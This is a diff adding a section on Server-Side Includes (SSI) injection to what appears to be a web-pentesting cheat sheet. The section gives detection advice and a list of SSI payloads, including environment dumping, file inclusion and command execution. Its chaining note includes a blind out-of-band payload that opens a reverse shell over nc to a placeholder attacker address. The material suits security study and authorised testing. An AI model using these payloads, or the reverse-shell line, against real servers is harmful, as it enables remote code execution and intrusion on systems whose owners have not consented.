@@ -97,6 +97,25 @@ window.location = userControlled  // URL scheme bypass → JS execution
 
 ---
 
+## SSI Injection (Server-Side Includes)
+
+SSI injection occurs when user input is reflected into files parsed by the web server with `.shtml`/.`stm`/`.shtm` extensions or SSI directives enabled.
+
+**Detection:** Find pages accepting user input (forms, URL params, headers) that feed into `.shtml` files or where the server processes SSI directives.
+
+**Payloads:**
+```html
+<!--#echo var="DATE_LOCAL" -->        <!-- Print date -->
+<!--#printenv -->                      <!-- Print all env variables -->
+<!--#include file="includefile.html" --> <!-- File inclusion -->
+<!--#exec cmd="id" -->                  <!-- Command execution -->
+```
+
+**Chaining:** SSI injection with file write upload → write a `.shtml` file with SSI directives → RCE. For blind SSI, use OOB:
+```html
+<!--#exec cmd="mkfifo /tmp/foo;nc YOUR_IP PORT 0</tmp/foo|/bin/bash 1>/tmp/foo;rm /tmp/foo" -->
+```
+
 ## Payload & Detection Patterns
 
 ### Template Injection Probes
